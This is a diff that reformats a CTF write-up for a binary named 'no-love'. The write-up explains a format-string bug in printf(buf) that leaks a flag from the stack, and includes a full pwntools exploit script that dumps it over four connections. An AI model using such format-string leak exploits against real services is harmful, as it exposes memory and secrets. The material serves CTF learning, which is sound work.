@@ -26,8 +26,8 @@ checksec:
 
 `main` in this PIE/Full-RELRO binary does the following:
 
-<div class="code">
-<pre><code>127f  load canary into [rbp-8]
+```text
+127f  load canary into [rbp-8]
 128e..13ef  zero 0x110 bytes of locals
 13f5  call init()
 1410  call open("flag.txt", 0, 0)
@@ -36,15 +36,15 @@ checksec:
 146f  call printf("Your format string: ")
 1488  call read(0, rbp-0x130, 0x1f)       ; 31 bytes of format string
 149c  call printf(buf)
-14b3  canary check</code></pre>
-</div>
+14b3  canary check
+```
 
 Two buffers matter:
 
-<div class="code">
-<pre><code>format buffer   rbp-0x130
-flag buffer     rbp-0x110   (0x20 bytes higher)</code></pre>
-</div>
+```text
+format buffer   rbp-0x130
+flag buffer     rbp-0x110   (0x20 bytes higher)
+```
 
 The canary is checked, but it is never touched: the 31-byte `read` cannot reach it.
 
@@ -54,12 +54,12 @@ The canary is checked, but it is never touched: the 31-byte `read` cannot reach 
 
 Local probing with a marker gives:
 
-<div class="code">
-<pre><code>arg 12 -&gt; "NVR{LOCA"
-arg 13 -&gt; "L_LEAK_M"
-arg 14 -&gt; "ARKER_AB"
-arg 15 -&gt; "CDEFGH}\n"</code></pre>
-</div>
+```text
+arg 12 -> "NVR{LOCA"
+arg 13 -> "L_LEAK_M"
+arg 14 -> "ARKER_AB"
+arg 15 -> "CDEFGH}\n"
+```
 
 The 31-byte input limit (`0x1f`) fits only about four specifiers per run, and unlike Echo-chamber this program performs a **single** `printf` — there is no loop, so one connection yields one line.
 
@@ -69,60 +69,59 @@ Use four connections, each dumping four qwords (`%12$lx` .. `%15$lx`, then `%16$
 
 Run `python3 exploit.py <host> <port> REMOTE` (add `GDB` for a debugger session):
 
-<div class="code">
-  <div class="code-cap">exploit.py</div>
-<pre><code><span class="k">import</span> sys
-<span class="k">from</span> pwn <span class="k">import</span> *
-<!-- -->
-<span class="k">def</span> start(argv=[], *a, **kw):
-    <span class="k">if</span> args.GDB:
-        <span class="k">return</span> gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
-    <span class="k">elif</span> args.REMOTE:
-        <span class="k">return</span> remote(sys.argv[<span class="n">1</span>], int(sys.argv[<span class="n">2</span>]), *a, **kw)
-    <span class="k">else</span>:
-        <span class="k">return</span> process([exe] + argv, *a, **kw)
-<!-- -->
-gdbscript = <span class="s">'''
+```python title="exploit.py"
+import sys
+from pwn import *
+
+def start(argv=[], *a, **kw):
+    if args.GDB:
+        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
+    elif args.REMOTE:
+        return remote(sys.argv[1], int(sys.argv[2]), *a, **kw)
+    else:
+        return process([exe] + argv, *a, **kw)
+
+gdbscript = '''
 init-pwndbg
 set follow-fork-mode parent
 set follow-exec-mode same
 continue
-'''</span>.format(**locals())
-<!-- -->
-exe = <span class="s">'./x/no-love/no-love'</span>
-elf = context.binary = ELF(exe, checksec=<span class="k">False</span>)
-context.terminal = [<span class="s">'tmux'</span>, <span class="s">'splitw'</span>, <span class="s">'-h'</span>]
-context.log_level = <span class="s">'info'</span>   <span class="c"># 'debug' for packet tracing</span>
-<!-- -->
-<span class="k">def</span> logleak(name, val):  log.success(name+<span class="s">' = %#x'</span> % val)
-<span class="k">def</span> loglibc(): log.success(<span class="s">'libc addr = %#x'</span> % libc.address)
-<span class="k">def</span> logpie(): log.success(<span class="s">'pie addr = %#x'</span> % elf.address)
-<span class="k">def</span> sa(delim,data): <span class="k">return</span> io.sendafter(delim,data)
-<span class="k">def</span> sla(delim,line): <span class="k">return</span> io.sendlineafter(delim,line)
-<span class="k">def</span> sl(line): <span class="k">return</span> io.sendline(line)
-<!-- -->
-<!-- -->
-<span class="c"># ===========================================================</span>
-<span class="c">#                    EXPLOIT GOES HERE</span>
-<span class="c"># ===========================================================</span>
-<!-- -->
-<span class="c"># printf(buf) leaks flag[128] as raw qwords from arg 12.</span>
-<span class="c"># Single read(0, buf, 0x1f) -&gt; one 31-byte line per connection, 4 args each.</span>
-<!-- -->
-flag = b<span class="s">""</span>
-<span class="k">for</span> lo <span class="k">in</span> (<span class="n">12</span>, <span class="n">16</span>, <span class="n">20</span>, <span class="n">24</span>):
+'''.format(**locals())
+
+exe = './x/no-love/no-love'
+elf = context.binary = ELF(exe, checksec=False)
+context.terminal = ['tmux', 'splitw', '-h']
+context.log_level = 'info'   # 'debug' for packet tracing
+
+def logleak(name, val):  log.success(name+' = %#x' % val)
+def loglibc(): log.success('libc addr = %#x' % libc.address)
+def logpie(): log.success('pie addr = %#x' % elf.address)
+def sa(delim,data): return io.sendafter(delim,data)
+def sla(delim,line): return io.sendlineafter(delim,line)
+def sl(line): return io.sendline(line)
+
+
+# ===========================================================
+#                    EXPLOIT GOES HERE
+# ===========================================================
+
+# printf(buf) leaks flag[128] as raw qwords from arg 12.
+# Single read(0, buf, 0x1f) -> one 31-byte line per connection, 4 args each.
+
+flag = b""
+for lo in (12, 16, 20, 24):
     io = start()
-    sa(b<span class="s">'Your format string: '</span>,
-       b<span class="s">"."</span>.join((<span class="s">"%%%d$lx"</span> % i).encode() <span class="k">for</span> i <span class="k">in</span> range(lo, lo + <span class="n">4</span>)))
-    line = io.recvrepeat(<span class="n">2</span>)
+    sa(b'Your format string: ',
+       b".".join(("%%%d$lx" % i).encode() for i in range(lo, lo + 4)))
+    line = io.recvrepeat(2)
     io.close()
-    <span class="k">for</span> chunk <span class="k">in</span> line.split(b<span class="s">"."</span>):
-        <span class="k">try</span>:
-            flag += int(chunk.strip(), <span class="n">16</span>).to_bytes(<span class="n">8</span>, <span class="s">"little"</span>)
-        <span class="k">except</span> ValueError:
+    for chunk in line.split(b"."):
+        try:
+            flag += int(chunk.strip(), 16).to_bytes(8, "little")
+        except ValueError:
             pass
-    <span class="k">if</span> b<span class="s">"}"</span> <span class="k">in</span> flag:
+    if b"}" in flag:
         break
-<!-- -->
-log.success(<span class="s">"flag = "</span> + flag[: flag.index(b<span class="s">"}"</span>) + <span class="n">1</span>].decode(errors=<span class="s">"replace"</span>))</code></pre>
-</div>
+
+log.success("flag = " + flag[: flag.index(b"}") + 1].decode(errors="replace"))
+```
